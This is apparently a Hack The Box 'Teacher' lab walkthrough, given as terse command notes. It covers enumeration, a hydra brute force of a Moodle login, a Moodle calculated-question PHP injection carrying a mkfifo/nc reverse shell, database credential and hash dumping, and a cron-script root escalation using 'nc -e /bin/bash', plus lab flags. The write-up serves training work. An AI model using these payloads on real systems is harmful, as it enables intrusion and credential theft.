@@ -1,0 +1,202 @@
+--------
+Teacher
+--------
+
+
+sudo nmap 10.129.109.186 -p- -sC -sV -sS --min-rate 4000
+
+PORT   STATE SERVICE VERSION
+80/tcp open  http    Apache httpd 2.4.25 ((Debian))
+|_http-server-header: Apache/2.4.25 (Debian)
+|_http-title: Blackhat highschool
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 15.94 seconds
+----------------------------------------------------------------------------------------------------------------------------------------
+
+echo 10.129.109.186 teacher.htb | sudo tee -a /etc/hosts
+----------------------------------------------------------------------------------------------------------------------------------------
+
+gobuster dir -u http://teacher.htb -w /usr/share/wordlists/dirb/common.txt -x txt,html,zip,php -t 20
+...
+/css                  (Status: 301) [Size: 308] [--> http://teacher.htb/css/]
+/fonts                (Status: 301) [Size: 310] [--> http://teacher.htb/fonts/]
+/gallery.html         (Status: 200) [Size: 8254]
+/images               (Status: 301) [Size: 311] [--> http://teacher.htb/images/]
+/index.html           (Status: 200) [Size: 8028]
+/index.html           (Status: 200) [Size: 8028]
+/javascript           (Status: 301) [Size: 315] [--> http://teacher.htb/javascript/]
+/js                   (Status: 301) [Size: 307] [--> http://teacher.htb/js/]
+/manual               (Status: 301) [Size: 311] [--> http://teacher.htb/manual/]
+/moodle               (Status: 301) [Size: 311] [--> http://teacher.htb/moodle/]
+/phpmyadmin           (Status: 403) [Size: 276]
+/server-status        (Status: 403) [Size: 276]
+----------------------------------------------------------------------------------------------------------------------------------------
+
+wget -r http://teacher.htb/images
+---
+
+ls -lahiSr ~/teacher.htb/images
+...
+5.png
+...
+----------------------------------------------------------------------------------------------------------------------------------------
+
+file 5.png
+5.png: ASCII text
+----------------------------------------------------------------------------------------------------------------------------------------
+
+cat 5.png
+
+Hi Servicedesk,
+
+I forgot the last charachter of my password. The only part I remembered is Th4C00lTheacha.
+
+Could you guys figure out what the last charachter is, or just reset it?
+
+Thanks,
+Giovanni
+----------------------------------------------------------------------------------------------------------------------------------------
+
+curl http://teacher.htb/moodle/ | grep ?id=
+
+.....href="http://teacher.htb/moodle/course/view.php?id=2">Algebra</a></h3><div.....
+----------------------------------------------------------------------------------------------------------------------------------------
+
+bash -c "for ((i=0; i<\${#2}; i++)); do printf '%s%s\n' \"\$1\" \"\${2:i:1}\"; done" _ 'Th4C00lTheacha' '0123456789abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ!"#$%&*+,-./:;<=>?@[\]^_{|}~' > passwords
+----------------------------------------------------------------------------------------------------------------------------------------
+
+ hydra -l Giovanni -P passwords teacher.htb http-post-form "/moodle/login/index.php:anchor=&username=^USER^&password=^PASS^&rememberusername=1:Invalid login"
+Hydra v9.5 (c) 2023 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
+
+Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2026-12-05 06:39:48
+[DATA] max 16 tasks per 1 server, overall 16 tasks, 95 login tries (l:1/p:95), ~6 tries per task
+[DATA] attacking http-post-form://teacher.htb:80/moodle/login/index.php:anchor=&username=^USER^&password=^PASS^&rememberusername=1:Invalid login
+[80][http-post-form] host: teacher.htb   login: Giovanni   password: Th4C00lTheacha#
+1 of 1 target successfully completed, 1 valid password found
+----------------------------------------------------------------------------------------------------------------------------------------
+
+user: Giovanni
+password: Th4C00lTheacha#
+----------------------------------------------------------------------------------------------------------------------------------------
+
+nc -lvnp 4444
+----------------------------------------------------------------------------------------------------------------------------------------
+
+configure the calculte quetions wtih it answer /*{a*/`$_GET[0]`;//{x}}
+
+and go to http://teacher.htb/moodle/question/question.php?returnurl=%2Fmod%2Fquiz%2Fedit.php%3Fcmid%3D7%26addonpage%3D0&appendqnumstring=addquestion&scrollpos=0&id=6&wizardnow=datasetitems&cmid=7&0=rm%20/tmp/f;mkfifo%20/tmp/f;cat%20/tmp/f|/bin/sh%20-i%202%3E%261|nc%2010.10.14.39%204444%20%3E/tmp/f
+----------------------------------------------------------------------------------------------------------------------------------------
+
+www-data@teacher:/var/www/html/moodle$ cat config.php
+cat config.php
+<?php  // Moodle configuration file
+
+unset($CFG);
+global $CFG;
+$CFG = new stdClass();
+
+$CFG->dbtype    = 'mariadb';
+$CFG->dblibrary = 'native';
+$CFG->dbhost    = 'localhost';
+$CFG->dbname    = 'moodle';
+$CFG->dbuser    = 'root';
+$CFG->dbpass    = 'Welkom1!';
+$CFG->prefix    = 'mdl_';
+$CFG->dboptions = array (
+  'dbpersist' => 0,
+  'dbport' => 3306,
+  'dbsocket' => '',
+  'dbcollation' => 'utf8mb4_unicode_ci',
+);
+
+$CFG->wwwroot   = 'http://teacher.htb/moodle';
+$CFG->dataroot  = '/var/www/moodledata';
+$CFG->admin     = 'admin';
+
+$CFG->directorypermissions = 0777;
+
+require_once(__DIR__ . '/lib/setup.php');
+
+// There is no php closing tag in this file,
+// it is intentional because it prevents trailing whitespace problems!
+----------------------------------------------------------------------------------------------------------------------------------------
+
+www-data@teacher:/var/www/html/moodle$ mysql -u root -p
+Enter password: Welkom1!
+...
+show databases;
++--------------------+
+| Database           |
++--------------------+
+| information_schema |
+| moodle             |
+| mysql              |
+| performance_schema |
+| phpmyadmin         |
++--------------------+
+5 rows in set (0.01 sec)
+
+MariaDB [(none)]> use moodle;
+use moodle;
+
+Database changed
+----------------------------------------------------------------------------------------------------------------------------------------
+
+MariaDB [moodle]> select username, password from mdl_user;
++-------------+--------------------------------------------------------------+
+| username    | password                                                     |
++-------------+--------------------------------------------------------------+
+| guest       | $2y$10$ywuE5gDlAlaCu9R0w7pKW.UCB0jUH6ZVKcitP3gMtUNrAebiGMOdO |
+| admin       | $2y$10$7VPsdU9/9y2J4Mynlt6vM.a4coqHRXsNTOq/1aA6wCWTsF2wtrDO2 |
+| giovanni    | $2y$10$38V6kI7LNudORa7lBAT0q.vsQsv4PemY7rf/M1Zkj/i1VqLO0FSYO |
+| Giovannibak | 7a860966115182402ed06375cf0a22af                             |
++-------------+--------------------------------------------------------------+
+4 rows in set (0.01 sec)
+----------------------------------------------------------------------------------------------------------------------------------------
+
+use https://crackstation.net/
+
+Hash	                            Type	Result
+7a860966115182402ed06375cf0a22af	md5	    expelled
+----------------------------------------------------------------------------------------------------------------------------------------
+
+www-data@teacher:/var/www/html/moodle$ su giovanni
+Password: expelled
+----------------------------------------------------------------------------------------------------------------------------------------
+
+giovanni@teacher:~$ cat user.txt
+
+4e912629e7608df5c70aeaeee5820fab
+----------------------------------------------------------------------------------------------------------------------------------------
+
+use pspy for search files
+
+.... | /bin/sh -c /usr/bin/backup.sh
+----------------------------------------------------------------------------------------------------------------------------------------
+
+cat /usr/bin/backup.sh
+
+#!/bin/bash
+cd /home/giovanni/work;
+tar -czvf tmp/backup_courses.tar.gz courses/*;
+cd tmp;
+tar -xf backup_courses.tar.gz;
+chmod 777 * -R;
+----------------------------------------------------------------------------------------------------------------------------------------
+
+nc -lvnp 1234
+----------------------------------------------------------------------------------------------------------------------------------------
+
+giovanni@teacher:~/work/tmp$ ln -s /usr/bin/backup.sh
+----------------------------------------------------------------------------------------------------------------------------------------
+
+giovanni@teacher:~/work/tmp$ echo "nc -e /bin/bash 10.10.14.39 1234" >> /usr/bin/backup.sh
+----------------------------------------------------------------------------------------------------------------------------------------
+
+Listening on 0.0.0.0 1234
+...
+cat /root/root.txt
+
+e7c8ab17e860e6b9f7174ba2e766bc7f
+----------------------------------------------------------------------------------------------------------------------------------------
